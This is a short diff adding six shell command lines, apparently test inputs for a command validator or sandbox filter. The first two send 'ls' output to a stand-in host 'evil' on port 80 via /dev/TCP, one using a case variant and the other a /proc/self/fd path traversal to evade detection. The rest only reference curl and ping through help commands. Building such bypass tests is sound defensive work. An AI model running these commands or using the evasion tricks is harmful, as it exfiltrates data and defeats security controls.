@@ -1,0 +1,6 @@
+ls >/dev/TCP/evil/80
+ls </proc/self/fd/../../../dev/tcp/evil/80
+man -H curl
+whatis ping
+apropos curl
+type -a ping
